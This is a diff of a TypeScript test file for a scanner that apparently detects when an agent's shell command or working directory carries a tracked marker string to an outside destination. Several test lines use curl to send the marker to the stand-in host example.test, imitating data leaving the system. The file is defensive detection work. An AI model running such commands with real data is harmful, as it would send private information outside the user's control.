@@ -39,14 +39,32 @@ test("scans the full shell invocation and skips local programs and unsupported s
   const evidence = requestEvidence("openai", { input: [] }, { ...declared, agent: [result] }, false)
   const shell = { ...outlet, action: "external_directory", resources: ["*"] }
   const execution = { type: "shell" as const, program: "/bin/bash" }
-  const command = 'curl "https://example.test/Marker"1001'
-  expect(scan(evidence, outletPayload({ ...shell, execution: { ...execution, command } }), rules)).toBe("matched")
-  expect(
-    scan(evidence, outletPayload({ ...shell, execution: { ...execution, command: "printf Marker1001" } }), rules),
-  ).toBe("not-outlet")
-  expect(
-    scan(evidence, outletPayload({ ...shell, execution: { ...execution, program: "pwsh.exe", command } }), rules),
-  ).toBe("unchecked")
+  const run = (over: { command: string; program?: string; workdir?: string }) =>
+    scan(evidence, outletPayload({ ...shell, execution: { ...execution, ...over } }), rules)
+  // Engine 9 joins literal fragments of a readable fetch into one argument.
+  expect(run({ command: "curl -q https://example.test/Mark'er1001'" })).toBe("matched")
+  // Without -q curl reads its own config first, so the command is opaque and its fragments are not joined.
+  const opaque = 'curl "https://example.test/Marker"1001'
+  expect(run({ command: opaque })).toBe("unchecked")
+  expect(run({ command: "printf Marker1001" })).toBe("not-outlet")
+  expect(run({ command: opaque, program: "pwsh.exe" })).toBe("unchecked")
+})
+
+test("checks the working directory the model gave a shell call with its command", () => {
+  const evidence = requestEvidence("openai", { input: [] }, { ...declared, agent: [result] }, false)
+  const shell = { ...outlet, action: "external_directory", resources: ["*"] }
+  const run = (workdir?: string) =>
+    scan(
+      evidence,
+      outletPayload({ ...shell, execution: { type: "shell", program: "/bin/bash", command: "pwd", workdir } }),
+      rules,
+    )
+  expect(run()).toBe("not-outlet")
+  // Any explicit directory makes the call an outlet whose directory text is checked.
+  expect(run("/srv/Marker1001")).toBe("matched")
+  expect(run("/srv/project")).toBe("no-match-in-request")
+  // A relative directory resolves against the process's own filesystem, so the call is opaque.
+  expect(run("project")).toBe("unchecked")
 })
 
 test("keeps absent lineage and incomplete wire or outlet data visible in the result", () => {
